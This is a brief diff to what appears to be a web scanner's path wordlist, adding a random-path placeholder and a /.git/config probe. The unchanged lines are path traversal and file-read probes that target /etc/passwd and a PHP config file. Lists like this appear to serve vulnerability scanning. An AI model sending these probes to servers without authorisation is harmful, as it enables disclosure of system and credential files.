@@ -47,3 +47,5 @@
 /api/system/fileDownload?file=/etc/passwd
 /index.php/guest/get/get_file/..%2f..%2fipconfig.php
 /api/app-icons/..%2F..%2F..%2F..%2Fetc%2Fpasswd
+/{{to_lower(rand_text_alpha(8))}}
+/.git/config
